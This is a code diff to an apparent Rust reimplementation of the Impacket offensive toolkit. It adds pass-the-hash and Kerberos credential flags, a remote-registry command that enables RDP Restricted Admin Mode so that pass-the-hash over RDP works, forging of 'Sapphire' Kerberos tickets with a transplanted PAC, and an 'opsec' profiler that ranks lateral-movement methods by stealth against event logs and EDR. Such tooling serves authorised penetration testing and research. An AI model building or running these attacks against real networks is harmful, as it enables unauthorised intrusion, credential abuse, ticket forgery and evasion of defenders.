@@ -217,18 +217,50 @@ fn parse_compat_flag(args: &[String]) -> AdCompatProfile {
     AdCompatProfile::UniversalAuto
 }
 
-/// Parses `arg0` as a target spec, applying an optional `-hashes LM:NT` flag.
+/// Parses `arg0` as a target spec, applying optional universal credential & connection flags:
+/// `-hashes <LM:NT>`, `-p` / `-password <PASS>`, `-k` / `-use-kerberos`, `-no-pass`, `-aesKey <HEX>`,
+/// `-dc-ip <IP>`, `-target-ip <IP>`, `-proxy <URL>`.
 fn parse_target_with_hashes(args: &[String]) -> Result<TargetSpec, String> {
     if args.is_empty() {
         return Err("missing TARGET ([[domain/]user[:password]@]<host>)".into());
     }
     let mut spec = TargetSpec::parse(&args[0]).map_err(|e| e.to_string())?;
-    for i in 1..args.len() {
-        if args[i] == "-hashes" && i + 1 < args.len() {
-            spec = spec.with_hashes(&args[i + 1]).map_err(|e| e.to_string())?;
-        } else if (args[i] == "-proxy" || args[i] == "--proxy") && i + 1 < args.len() {
-            spec = spec.with_proxy_url(&args[i + 1]).map_err(|e| e.to_string())?;
+    let mut i = 1;
+    while i < args.len() {
+        match args[i].as_str() {
+            "-hashes" if i + 1 < args.len() => {
+                spec = spec.with_hashes(&args[i + 1]).map_err(|e| e.to_string())?;
+                i += 1;
+            }
+            "-p" | "-password" if i + 1 < args.len() => {
+                spec = spec.with_password(&args[i + 1]);
+                i += 1;
+            }
+            "-k" | "-use-kerberos" => {
+                spec = spec.with_kerberos(true);
+            }
+            "-no-pass" => {
+                spec = spec.with_no_pass(true);
+            }
+            "-aesKey" if i + 1 < args.len() => {
+                spec = spec.with_aes_key(&args[i + 1]).map_err(|e| e.to_string())?;
+                i += 1;
+            }
+            "-dc-ip" if i + 1 < args.len() => {
+                spec = spec.with_dc_ip(&args[i + 1]);
+                i += 1;
+            }
+            "-target-ip" if i + 1 < args.len() => {
+                spec = spec.with_target_ip(&args[i + 1]);
+                i += 1;
+            }
+            "-proxy" | "--proxy" if i + 1 < args.len() => {
+                spec = spec.with_proxy_url(&args[i + 1]).map_err(|e| e.to_string())?;
+                i += 1;
+            }
+            _ => {}
         }
+        i += 1;
     }
     spec = spec.with_compat_profile(parse_compat_flag(args));
     Ok(spec)
@@ -240,8 +272,10 @@ fn credential_from(spec: &TargetSpec) -> Result<SmbCredential, String> {
         Ok(SmbCredential::NtlmHashes(h.clone()))
     } else if let Some(p) = &spec.password {
         Ok(SmbCredential::Password(p.expose_secret().to_string()))
+    } else if spec.no_pass || (spec.username.is_empty() && spec.domain.is_empty()) {
+        Ok(SmbCredential::Password(String::new()))
     } else {
-        Err("authentication required: provide a password (user:pass@host) or -hashes LM:NT".into())
+        Err("authentication required: provide a password (user:pass@host), -hashes LM:NT, or -no-pass".into())
     }
 }
 
@@ -319,6 +353,7 @@ fn cmd_reg(args: &[String]) {
         println!("  add    -keyName <KEY> [-valueName <VAL>] [-type <TYPE>] [-data <DATA>]");
         println!("  delete -keyName <KEY> [-valueName <VAL>]");
         println!("  save   -keyName <KEY> -file <REMOTE_FILE>");
+        println!("  restricted-admin [enable|disable]           Query or toggle RDP Restricted Admin Mode");
         println!();
         println!("Options:");
         println!("  -hashes LM:NT      NTLM pass-the-hash authentication");
@@ -347,7 +382,7 @@ fn cmd_reg(args: &[String]) {
     let mut i = 1;
     while i < args.len() {
         match args[i].as_str() {
-            "query" | "add" | "delete" | "save" | "dump" | "export" => {
+            "query" | "add" | "delete" | "save" | "dump" | "export" | "restricted-admin" | "rdp-admin" => {
                 action = match args[i].as_str() {
                     "query" => "query",
                     "add" => "add",
@@ -355,6 +390,13 @@ fn cmd_reg(args: &[String]) {
                     "save" => "save",
                     "dump" => "dump",
                     "export" => "export",
+                    "restricted-admin" | "rdp-admin" => {
+                        if i + 1 < args.len() && !args[i + 1].starts_with('-') {
+                            data_str = Some(args[i + 1].clone());
+                            i += 1;
+                        }
+                        "restricted-admin"
+                    }
                     _ => unreachable!(),
                 };
             }
@@ -394,6 +436,44 @@ fn cmd_reg(args: &[String]) {
             _ => {}
         }
         i += 1;
+    }
+
+    if action == "restricted-admin" {
+        let result = (|| -> Result<(), CoreError> {
+            let transport = open_pipe_transport(&spec, "winreg", IFACE_RRP)?;
+            let mut client = RrpClient::new(transport);
+            if let Some(subcmd) = &data_str {
+                match subcmd.to_ascii_lowercase().as_str() {
+                    "enable" | "1" | "on" | "true" => {
+                        client.set_rdp_restricted_admin(true)?;
+                        println!("[+] Successfully ENABLED RDP Restricted Admin Mode (DisableRestrictedAdmin=0).");
+                        println!("[+] Pass-the-Hash / NTLM Network Logon over RDP is now PERMITTED.");
+                    }
+                    "disable" | "0" | "off" | "false" => {
+                        client.set_rdp_restricted_admin(false)?;
+                        println!("[+] Successfully DISABLED RDP Restricted Admin Mode (DisableRestrictedAdmin=1).");
+                    }
+                    other => {
+                        eprintln!("[-] Unknown setting '{}': use 'enable' or 'disable'", other);
+                    }
+                }
+            } else {
+                let enabled = client.query_rdp_restricted_admin()?;
+                if enabled {
+                    println!("[+] RDP Restricted Admin Mode: ENABLED (DisableRestrictedAdmin=0)");
+                    println!("[+] Pass-the-Hash / NTLM Network Logon over RDP is PERMITTED.");
+                } else {
+                    println!("[-] RDP Restricted Admin Mode: DISABLED (or not configured)");
+                    println!("[-] Pass-the-Hash over RDP is NOT permitted without credentials.");
+                }
+            }
+            Ok(())
+        })();
+        if let Err(e) = result {
+            eprintln!("[-] Error: {}", e);
+            std::process::exit(1);
+        }
+        return;
     }
 
     let key_str = match key_name {
@@ -1612,6 +1692,9 @@ fn display_directory_listing(entries: &[impacket_smb::SmbDirectoryEntry]) {
 
 fn cmd_smbexec(args: &[String]) {
     print!("{}", version::BANNER);
+    if args.iter().any(|a| a == "--opsec" || a == "-opsec") {
+        print_opsec_profile("smbexec");
+    }
     let spec = match parse_target_with_hashes(args) {
         Ok(s) => s,
         Err(e) => {
@@ -1655,8 +1738,78 @@ fn cmd_smbexec(args: &[String]) {
     }
 }
 
+pub fn print_opsec_profile(tool: &str) {
+    println!("[*] OPSEC Telemetry Risk Profile for '{}':", tool);
+    match tool.to_lowercase().as_str() {
+        "psexec" => {
+            println!("  [!] Risk Level     : CRITICAL / HIGH (Loudest Execution Method)");
+            println!("  [!] Event Log IDs  : EID 7045 (New Service Created), EID 4697 (Service Installed), EID 5145 (Network Share Accessed), EID 4688 (Process Creation)");
+            println!("  [!] Disk Artifacts : Service executable uploaded to ADMIN$ or C$\\Windows");
+            println!("  [!] Registry Keys  : HKLM\\SYSTEM\\CurrentControlSet\\Services\\<service_name>");
+            println!("  [!] EDR Triggers   : High-confidence alert on executable write to ADMIN$ followed by immediate Service creation");
+        }
+        "smbexec" => {
+            println!("  [!] Risk Level     : HIGH (Loud Service Creation)");
+            println!("  [!] Event Log IDs  : EID 7045 (Temporary Service Created), EID 4688 (cmd.exe %COMSPEC% child of services.exe), EID 5145 (ADMIN$ access)");
+            println!("  [!] Disk Artifacts : Temporary batch file / redirect output file on ADMIN$");
+            println!("  [!] EDR Triggers   : services.exe -> cmd.exe process parent anomaly flag");
+        }
+        "atexec" => {
+            println!("  [!] Risk Level     : MEDIUM (Task Scheduler API)");
+            println!("  [!] Event Log IDs  : EID 4698 (Task Created), EID 4699 (Task Deleted), EID 4702 (Task Updated), EID 4688 (Task Process Creation)");
+            println!("  [!] Disk Artifacts : Task XML in C:\\Windows\\System32\\Tasks\\, redirect file on ADMIN$");
+            println!("  [!] EDR Triggers   : Short-lived scheduled task creation and immediate deletion");
+        }
+        "wmiexec" => {
+            println!("  [!] Risk Level     : LOW-MEDIUM (WMI Execution)");
+            println!("  [!] Event Log IDs  : EID 4688 (Process Creation parented by wmiprvse.exe), EID 5861 (WMI Activity), EID 5145 (Share Object Accessed)");
+            println!("  [!] Disk Artifacts : Zero service binaries. Temporary output file on ADMIN$");
+            println!("  [!] EDR Triggers   : wmiprvse.exe -> cmd.exe process tree anomaly (monitored by Sysmon/CrowdStrike/Defender)");
+        }
+        "dcomexec" => {
+            println!("  [!] Risk Level     : VERY LOW (High Stealth)");
+            println!("  [!] Event Log IDs  : EID 4688 (Process Creation parented by explorer.exe), EID 5145 (Share Object Accessed)");
+            println!("  [!] Disk Artifacts : Zero service creation, zero scheduled task");
+            println!("  [!] EDR Triggers   : Explorer.exe parent looks like interactive user execution, masking the lateral movement");
+        }
+        "winrm" => {
+            println!("  [!] Risk Level     : VERY LOW (Legitimate Administrative Protocol)");
+            println!("  [!] Event Log IDs  : EID 4688 (Process Creation parented by wsmprovhost.exe), EID 91/6 (WinRM Activity)");
+            println!("  [!] Disk Artifacts : Zero disk artifacts. Output streamed in-memory via SOAP XML");
+            println!("  [!] EDR Triggers   : Appears as standard sysadmin management activity");
+        }
+        _ => {
+            println!("  [*] Generic Tool   : Standard MSRPC / SMB network telemetry");
+            println!("  [*] Event Log IDs  : EID 4624 (Logon Type 3 - Network), EID 5140/5145 (Share Access)");
+        }
+    }
+    println!();
+}
+
+fn cmd_opsec(args: &[String]) {
+    print!("{}", version::BANNER);
+    if args.is_empty() || args.iter().any(|a| a == "-h" || a == "--help") {
+        println!("Usage: impacket-rs opsec <TOOL_NAME|all>");
+        println!("       Predicts Windows Event Log IDs, disk artifacts, and EDR tripwires for lateral movement tools.");
+        println!();
+        println!("Supported tools: psexec, smbexec, atexec, wmiexec, dcomexec, winrm, all");
+        return;
+    }
+    let target = args[0].to_lowercase();
+    if target == "all" {
+        for t in &["psexec", "smbexec", "atexec", "wmiexec", "dcomexec", "winrm"] {
+            print_opsec_profile(t);
+        }
+    } else {
+        print_opsec_profile(&target);
+    }
+}
+
 fn cmd_psexec(args: &[String]) {
     print!("{}", version::BANNER);
+    if args.iter().any(|a| a == "--opsec" || a == "-opsec") {
+        print_opsec_profile("psexec");
+    }
     let spec = match parse_target_with_hashes(args) {
         Ok(s) => s,
         Err(e) => {
@@ -1716,6 +1869,9 @@ fn cmd_psexec(args: &[String]) {
 
 fn cmd_wmiexec(args: &[String]) {
     print!("{}", version::BANNER);
+    if args.iter().any(|a| a == "--opsec" || a == "-opsec") {
+        print_opsec_profile("wmiexec");
+    }
     let spec = match parse_target_with_hashes(args) {
         Ok(s) => s,
         Err(e) => {
@@ -1774,6 +1930,9 @@ fn cmd_wmiexec(args: &[String]) {
 
 fn cmd_dcomexec(args: &[String]) {
     print!("{}", version::BANNER);
+    if args.iter().any(|a| a == "--opsec" || a == "-opsec") {
+        print_opsec_profile("dcomexec");
+    }
     let spec = match parse_target_with_hashes(args) {
         Ok(s) => s,
         Err(e) => {
@@ -3530,6 +3689,9 @@ fn cmd_ticket_converter(args: &[String]) {
 
 fn cmd_atexec(args: &[String]) {
     print!("{}", version::BANNER);
+    if args.iter().any(|a| a == "--opsec" || a == "-opsec") {
+        print_opsec_profile("atexec");
+    }
     let spec = match parse_target_with_hashes(args) {
         Ok(s) => s,
         Err(e) => {
@@ -9188,6 +9350,7 @@ fn cmd_ticketer(args: &[String]) {
         eprintln!("    -spn <SPN>             Service Principal Name (default: krbtgt/DOMAIN)");
         eprintln!("    -duration <HOURS>      Ticket lifetime in hours (default: 10)");
         eprintln!("    -diamond <TICKET>      Diamond ticket: elevate genuine TGT (.ccache / .kirbi)");
+        eprintln!("    -sapphire <PAC_FILE>   Sapphire ticket: transplant authentic PAC (.pac, .ccache, .kirbi)");
         eprintln!("    -kirbi                 Export as Windows Mimikatz .kirbi format instead of .ccache");
         std::process::exit(1);
     }
@@ -9203,6 +9366,7 @@ fn cmd_ticketer(args: &[String]) {
     let mut duration_hours = 10u32;
     let mut as_kirbi = false;
     let mut diamond_file: Option<String> = None;
+    let mut sapphire_file: Option<String> = None;
     let mut output_file: Option<String> = None;
 
     let mut i = 0;
@@ -9245,6 +9409,10 @@ fn cmd_ticketer(args: &[String]) {
             }
             "-diamond" if i + 1 < args.len() => {
                 diamond_file = Some(args[i + 1].clone());
+                i += 2;
+            }
+            "-sapphire" if i + 1 < args.len() => {
+                sapphire_file = Some(args[i + 1].clone());
                 i += 2;
             }
             "-nthash" if i + 1 < args.len() => {
@@ -9340,7 +9508,97 @@ fn cmd_ticketer(args: &[String]) {
     println!("  Key EType      : {}", etype);
     println!("  Lifetime       : {} hours", duration_hours);
 
-    let ccache = if let Some(ref base_file) = diamond_file {
+    let ccache = if let Some(ref s_file) = sapphire_file {
+        println!("[*] Forging Sapphire ticket using authentic PAC: {}", s_file);
+        let pac_raw = match std::fs::read(s_file) {
+            Ok(b) => b,
+            Err(e) => {
+                eprintln!("[-] Error opening Sapphire PAC file {}: {}", s_file, e);
+                std::process::exit(1);
+            }
+        };
+
+        use impacket_krb5::ccache::CCache;
+        let authentic_pac = if let Ok(c) = CCache::parse(&pac_raw) {
+            if c.credentials.is_empty() {
+                eprintln!("[-] Sapphire file contains no credentials");
+                std::process::exit(1);
+            }
+            let t_der = &c.credentials[0].ticket;
+            match impacket_krb5::pac::extract_pac_from_ticket(t_der, etype, &key) {
+                Ok(pac) => pac.build(),
+                Err(_) => pac_raw,
+            }
+        } else if let Ok(c) = CCache::from_kirbi(&pac_raw) {
+            if c.credentials.is_empty() {
+                eprintln!("[-] Sapphire file contains no credentials");
+                std::process::exit(1);
+            }
+            let t_der = &c.credentials[0].ticket;
+            match impacket_krb5::pac::extract_pac_from_ticket(t_der, etype, &key) {
+                Ok(pac) => pac.build(),
+                Err(_) => pac_raw,
+            }
+        } else {
+            pac_raw
+        };
+
+        let mut base_ccache = if let Some(ref base_file) = diamond_file {
+            let raw = match std::fs::read(base_file) {
+                Ok(b) => b,
+                Err(e) => {
+                    eprintln!("[-] Error opening base ticket {}: {}", base_file, e);
+                    std::process::exit(1);
+                }
+            };
+            if let Ok(c) = CCache::parse(&raw) {
+                c
+            } else if let Ok(c) = CCache::from_kirbi(&raw) {
+                c
+            } else {
+                eprintln!("[-] Could not parse base ticket: file must be valid .ccache or .kirbi");
+                std::process::exit(1);
+            }
+        } else {
+            let opts = TicketOptions {
+                domain: domain.clone(),
+                username: "baseuser".to_string(),
+                domain_sid: domain_sid.clone(),
+                user_rid: 1000,
+                group_rids: vec![513],
+                spn: spn_parts.clone(),
+                key: key.clone(),
+                etype,
+                duration_hours,
+            };
+            match forge_ticket(&opts) {
+                Ok(c) => c,
+                Err(e) => {
+                    eprintln!("[-] Failed to generate base ticket for Sapphire grafting: {}", e);
+                    std::process::exit(1);
+                }
+            }
+        };
+
+        let base_ticket_der = &base_ccache.credentials[0].ticket;
+        let sapphire_ticket_bytes = match impacket_krb5::forge_sapphire_ticket(
+            base_ticket_der,
+            &key,
+            etype,
+            &authentic_pac,
+            Some(&username),
+        ) {
+            Ok(s) => s,
+            Err(e) => {
+                eprintln!("[-] Failed to forge Sapphire ticket: {}", e);
+                std::process::exit(1);
+            }
+        };
+
+        base_ccache.credentials[0].ticket = sapphire_ticket_bytes;
+        println!("[+] Successfully forged Sapphire ticket with authentic transplanted PAC.");
+        base_ccache
+    } else if let Some(ref base_file) = diamond_file {
         println!("[*] Forging Diamond ticket from genuine base ticket: {}", base_file);
         let raw = match std::fs::read(base_file) {
             Ok(b) => b,
@@ -14419,28 +14677,62 @@ fn cmd_rdp_check(args: &[String]) {
     use std::time::Duration;
 
     print!("{}", version::BANNER);
-    if args.is_empty() {
-        println!("Usage: impacket-rs rdp_check <HOST> [-port 3389] [-timeout <MS>]");
-        println!("  Audits Remote Desktop Protocol connection and security protocol negotiation ([MS-RDPBCGR])");
-        println!("  Detects TLS encryption support and CredSSP / NLA enforcement.");
+    if args.is_empty() || args.iter().any(|a| a == "-h" || a == "--help") {
+        println!("Usage: impacket-rs rdp_check <TARGET> [options]");
+        println!("  Audits Remote Desktop Protocol connection, security protocol negotiation ([MS-RDPBCGR]),");
+        println!("  and remote Restricted Admin Mode configuration via [MS-RRP].");
+        println!();
+        println!("Arguments:");
+        println!("  <TARGET>                       Target IP/host or [[domain/]user[:password]@]<target>");
+        println!();
+        println!("Options:");
+        println!("  -port <PORT>                   RDP port (default: 3389)");
+        println!("  -timeout <MS>                  Socket timeout in milliseconds (default: 5000)");
+        println!("  -hashes LM:NT                  NTLM hashes for remote registry access");
+        println!("  -check-restricted-admin        Query remote DisableRestrictedAdmin registry value via SMB [MS-RRP]");
+        println!("  -enable-restricted-admin       Enable Restricted Admin Mode (DisableRestrictedAdmin=0) via [MS-RRP]");
+        println!("  -disable-restricted-admin      Disable Restricted Admin Mode (DisableRestrictedAdmin=1) via [MS-RRP]");
         return;
     }
 
-    let host = &args[0];
-    let mut port = 3389u16;
+    let parsed_spec = parse_target_with_hashes(args).ok();
+    let host = parsed_spec
+        .as_ref()
+        .map(|s| s.remote_name.clone())
+        .unwrap_or_else(|| args[0].clone());
+
+    let mut port = parsed_spec.as_ref().and_then(|s| s.target_port).unwrap_or(3389);
     let mut timeout_ms = 5000u64;
+    let mut check_ra = false;
+    let mut enable_ra = false;
+    let mut disable_ra = false;
 
     let mut i = 1;
     while i < args.len() {
-        if args[i] == "-port" && i + 1 < args.len() {
-            port = args[i + 1].parse().unwrap_or(3389);
-            i += 2;
-        } else if args[i] == "-timeout" && i + 1 < args.len() {
-            timeout_ms = args[i + 1].parse().unwrap_or(5000);
-            i += 2;
-        } else {
-            i += 1;
+        match args[i].as_str() {
+            "-port" if i + 1 < args.len() => {
+                port = args[i + 1].parse().unwrap_or(3389);
+                i += 1;
+            }
+            "-timeout" if i + 1 < args.len() => {
+                timeout_ms = args[i + 1].parse().unwrap_or(5000);
+                i += 1;
+            }
+            "-check-restricted-admin" => {
+                check_ra = true;
+            }
+            "-enable-restricted-admin" => {
+                enable_ra = true;
+            }
+            "-disable-restricted-admin" => {
+                disable_ra = true;
+            }
+            "-hashes" if i + 1 < args.len() => {
+                i += 1;
+            }
+            _ => {}
         }
+        i += 1;
     }
 
     println!("[*] Connecting to RDP service at {}:{}...", host, port);
@@ -14561,6 +14853,54 @@ fn cmd_rdp_check(args: &[String]) {
         }
     } else {
         println!("  RDP Service responded with non-confirm frame (code 0x{:02X}).", body.get(1).copied().unwrap_or(0));
+    }
+
+    // Audit or toggle Restricted Admin mode if requested or if credentials are provided
+    let has_creds = parsed_spec.as_ref().is_some_and(|s| s.password.is_some() || s.hashes.is_some());
+    if check_ra || enable_ra || disable_ra || has_creds {
+        println!("\n[*] Auditing RDP Restricted Admin Mode via MS-RRP (\\pipe\\winreg)...");
+        if let Some(spec) = &parsed_spec {
+            if spec.username.is_empty() && spec.password.is_none() && spec.hashes.is_none() {
+                println!("[-] Remote Registry check requires administrative credentials: user:pass@host or -hashes LM:NT");
+            } else {
+                match open_pipe_transport(spec, "winreg", IFACE_RRP) {
+                    Ok(transport) => {
+                        let mut client = RrpClient::new(transport);
+                        if enable_ra {
+                            match client.set_rdp_restricted_admin(true) {
+                                Ok(()) => {
+                                    println!("[+] Successfully ENABLED RDP Restricted Admin Mode (DisableRestrictedAdmin = 0).");
+                                    println!("[+] Pass-the-Hash / NTLM Network Logon over RDP is now PERMITTED.");
+                                }
+                                Err(e) => eprintln!("[-] Failed enabling Restricted Admin Mode: {}", e),
+                            }
+                        } else if disable_ra {
+                            match client.set_rdp_restricted_admin(false) {
+                                Ok(()) => println!("[+] Successfully DISABLED RDP Restricted Admin Mode (DisableRestrictedAdmin = 1)."),
+                                Err(e) => eprintln!("[-] Failed disabling Restricted Admin Mode: {}", e),
+                            }
+                        } else {
+                            match client.query_rdp_restricted_admin() {
+                                Ok(true) => {
+                                    println!("[+] RDP Restricted Admin Mode: ENABLED (DisableRestrictedAdmin = 0)");
+                                    println!("[+] Pass-the-Hash / NTLM Network Logon over RDP is SUPPORTED on this host.");
+                                }
+                                Ok(false) => {
+                                    println!("[-] RDP Restricted Admin Mode: DISABLED (or not configured)");
+                                    println!("[-] Pass-the-Hash over RDP is NOT permitted without credentials. Use -enable-restricted-admin to enable.");
+                                }
+                                Err(e) => eprintln!("[-] Failed querying Restricted Admin Mode via winreg: {}", e),
+                            }
+                        }
+                    }
+                    Err(e) => {
+                        eprintln!("[-] Failed opening \\pipe\\winreg transport: {}", e);
+                    }
+                }
+            }
+        } else {
+            println!("[-] Administrative credentials required for Remote Registry check: user:pass@host or -hashes LM:NT");
+        }
     }
 }
 
@@ -15762,7 +16102,7 @@ fn main() {
         Some("raiseChild") | Some("raise-child") | Some("raisechild") => cmd_raise_child(&args[1..]),
         Some("smbpasswd") | Some("smb-passwd") => cmd_smbpasswd(&args[1..]),
         Some("split") => cmd_split(&args[1..]),
-        Some("ntlmrelayx") => cmd_ntlmrelayx(&args[1..]),
+        Some("ntlmrelayx") | Some("relay") => cmd_ntlmrelayx(&args[1..]),
         Some("compat-matrix") => cmd_compat_matrix(),
         Some("parse-target") => cmd_parse_target(&args[1..]),
         Some("ntlm-hash") => cmd_ntlm_hash(&args[1..]),
@@ -15771,6 +16111,7 @@ fn main() {
         Some("rpc-interfaces") => cmd_rpc_interfaces(),
         Some("bench-ndr") => cmd_bench_ndr(&args[1..]),
         Some("completions") | Some("completion") => cmd_completions(&args[1..]),
+        Some("opsec") => cmd_opsec(&args[1..]),
         Some("keylistattack") | Some("keylistdump") | Some("keylist") => {
             cmd_keylistattack(&args[1..])
         }
@@ -15933,5 +16274,45 @@ mod tests {
         let pwsh = completions::generate_powershell();
         assert!(pwsh.contains("Register-ArgumentCompleter"));
         assert!(pwsh.contains("impacket-rs"));
+    }
+
+    #[test]
+    fn test_parse_target_with_universal_credential_flags() {
+        let args = vec![
+            "corp.local/admin@192.168.1.10".to_string(),
+            "-p".to_string(),
+            "Secret123!".to_string(),
+            "-dc-ip".to_string(),
+            "192.168.1.1".to_string(),
+            "-target-ip".to_string(),
+            "192.168.1.10".to_string(),
+            "-k".to_string(),
+        ];
+        let spec = parse_target_with_hashes(&args).unwrap();
+        assert_eq!(spec.domain, "corp.local");
+        assert_eq!(spec.username, "admin");
+        assert_eq!(spec.password.as_ref().map(|p| p.expose_secret()), Some("Secret123!"));
+        assert_eq!(spec.dc_ip.as_deref(), Some("192.168.1.1"));
+        assert_eq!(spec.target_ip.as_deref(), Some("192.168.1.10"));
+        assert!(spec.use_kerberos);
+
+        // Test -hashes and -aesKey
+        let args_hash = vec![
+            "admin@10.0.0.1".to_string(),
+            "-hashes".to_string(),
+            ":31d6cfe0d16ae931b73c59d7e0c089c0".to_string(),
+            "-aesKey".to_string(),
+            "00112233445566778899aabbccddeeff00112233445566778899aabbccddeeff".to_string(),
+        ];
+        let spec_hash = parse_target_with_hashes(&args_hash).unwrap();
+        assert!(spec_hash.hashes.is_some());
+        assert!(spec_hash.aes_key.is_some());
+        assert_eq!(spec_hash.aes_key.as_ref().unwrap().len(), 32);
+        assert!(spec_hash.use_kerberos);
+    }
+
+    #[test]
+    fn test_sniffer_synthetic_dissector_suite() {
+        run_sniffer_dissector_tests();
     }
 }
